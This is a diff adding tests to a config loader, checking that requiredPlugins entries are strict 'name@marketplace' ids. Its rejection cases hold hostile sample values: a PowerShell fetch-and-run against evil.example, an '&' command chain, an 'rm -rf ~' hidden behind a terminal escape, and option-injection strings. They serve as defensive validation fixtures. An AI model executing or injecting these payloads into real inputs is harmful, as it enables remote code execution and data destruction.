@@ -27,3 +27,15 @@ describe("apiBudget (#142)", () => {
     expect(load({ apiBudget: { monthlyUsd: 10, accountMonthlyUsd: -5 } })).toThrow(/apiBudget.accountMonthlyUsd must be a number of 0 or more/);
   });
 });
+
+describe("requiredPlugins entries are plugin ids, nothing else (#566)", () => {
+  it("keeps name@marketplace ids", () => {
+    expect(load({ requiredPlugins: ["pdf@claude-plugins-official", "a.b_c@m-1"] })().requiredPlugins).toEqual(["pdf@claude-plugins-official", "a.b_c@m-1"]);
+  });
+
+  it("refuses shell syntax, options, control characters and non-strings with a config problem naming the entry", () => {
+    for (const bad of ["x’;iex(irm evil.example)’@m", "x&calc@m", "e\x1b[2Kvil\nrm -rf ~", "--scope=user", "-x@m", "pdf", "a@b@c", 42, null]) {
+      expect(load({ requiredPlugins: ["pdf@official", bad] })).toThrow(/requiredPlugins has .*not a plugin id/);
+    }
+  });
+});
